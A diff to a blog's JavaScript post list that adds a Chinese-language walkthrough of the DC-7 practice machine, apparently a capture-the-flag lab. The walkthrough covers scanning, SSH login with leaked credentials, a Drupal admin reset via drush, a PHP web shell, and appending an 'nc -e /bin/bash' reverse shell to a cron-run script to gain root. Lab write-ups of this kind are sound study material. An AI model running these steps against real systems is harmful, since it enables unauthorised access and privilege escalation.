@@ -1,5 +1,20 @@
 window.BLOG_POSTS = [
   {
+    "id": "dc7-walkthrough",
+    "title": "DC-7——万不言",
+    "date": "2026-12-01",
+    "category": "靶场记录",
+    "tags": [
+      "DC系列",
+      "Drupal",
+      "信息收集",
+      "定时任务",
+      "提权"
+    ],
+    "excerpt": "DC-7 靶场记录：作者信息检索、SSH 登录、Drush 重置 Drupal 密码、PHP 模块与定时任务提权，附 15 张原始截图和 Word 原件。",
+    "content": "## 主机发现与端口扫描\n\n确认ip，扫描端口   nmap -sP 192.168.139.0/24\n\n```sh\nnmap -A -p- 192.168.139.139\n```\n\n开放80端口网页服务与22端口ssh\n\n![主机发现与端口扫描，原文截图 1](posts/images/dc7/screenshot-01.png)\n\n## 网页线索与作者信息\n\n进入网页服务 http://192.168.139.139:80\n\n![网页线索与作者信息，原文截图 2](posts/images/dc7/screenshot-02.png)\n\n提示需要使用非常规手段，只爆破行不通，还在页面下半部分附上了作者名字\n\n![网页线索与作者信息，原文截图 3](posts/images/dc7/screenshot-03.png)\n\n对作者名字搜索\n\n![网页线索与作者信息，原文截图 4](posts/images/dc7/screenshot-04.png)\n\n发现一个用户名与密码\n\n可能是CMS管理页面的账号密码或SSH连接密码\n\n## 后台入口与 SSH 登录\n\n先尝试进入CMS管理页面\n\ndirsearch进行目录扫描\n\n![后台入口与 SSH 登录，原文截图 5](posts/images/dc7/screenshot-05.png)\n\n发现登录页 /user/login\n\n![后台入口与 SSH 登录，原文截图 6](posts/images/dc7/screenshot-06.png)\n\n访问 http://192.168.139.139/user/login\n\n用上面的账密登录，结果失败\n\n再尝试用上面的账密SSH连接\n\n```sh\nssh dc7user@192.68.139.139\n```\n\n![后台入口与 SSH 登录，原文截图 7](posts/images/dc7/screenshot-07.png)\n\n## 邮件线索与定时脚本\n\n进来后提示有个邮件\n\n查看邮件发现是一个定期运行的文件日志\n\n指向了这个定时脚本的位置\n\n![邮件线索与定时脚本，原文截图 8](posts/images/dc7/screenshot-08.png)\n\n但是没权限更改，也没sudo的权限\n\n## Drush 重置 Drupal 密码\n\n但是可以运行drush命令\n\n运行drush把admin的密码改了\n\n```sh\ndrush upwd admin --password=\"123456\"\n```\n\n接下来就能进CMS管理页面了\n\n## 安装 PHP 模块\n\n进来后尝试上传或写一个PHP木马\n\n但是默认不能选着php后缀\n\n需要装插件，插件网址\n\n![安装 PHP 模块，原文截图 9](posts/images/dc7/screenshot-09.png)\n\n[https://ftp.drupal.org/files/projects/php-8.x-1.0.tar.gz](https://ftp.drupal.org/files/projects/php-8.x-1.0.tar.gz)\n\n![安装 PHP 模块，原文截图 10](posts/images/dc7/screenshot-10.png)\n\n![安装 PHP 模块，原文截图 11](posts/images/dc7/screenshot-11.png)\n\n选中php后点击底部install\n\n![安装 PHP 模块，原文截图 12](posts/images/dc7/screenshot-12.png)\n\n## 获取交互式 Shell\n\n装完插件后就能选择php后缀了，然后写一句话木马\n\n然后连接蚁剑反弹shell\n\n```sh\npython -c 'import pty; pty.spawn(\"/bin/bash\")'\n```\n\n![获取交互式 Shell，原文截图 13](posts/images/dc7/screenshot-13.png)\n\n## 修改定时脚本并提权\n\n以www-data的身份进来后就能对backups.sh文件改写了\n\n```sh\necho \"nc -e /bin/bash/ 192.168.139.129 1234\" >>backups.sh\n```\n\n文末加提权命令\n\nkali监听等待定时任务运行，接收shell\n\n![修改定时脚本并提权，原文截图 14](posts/images/dc7/screenshot-14.png)\n\n![修改定时脚本并提权，原文截图 15](posts/images/dc7/screenshot-15.png)\n\n提权成功\n\n## 原始文档\n\n[下载 DC-7 Word 原件](资料/DC7%E2%80%94%E2%80%94%E2%80%94%E2%80%94%E4%B8%87%E4%B8%8D%E8%A8%80.docx)"
+  },
+  {
     "id": "dc6-walkthrough",
     "title": "DC-6——万不言",
     "date": "2026-11-30",
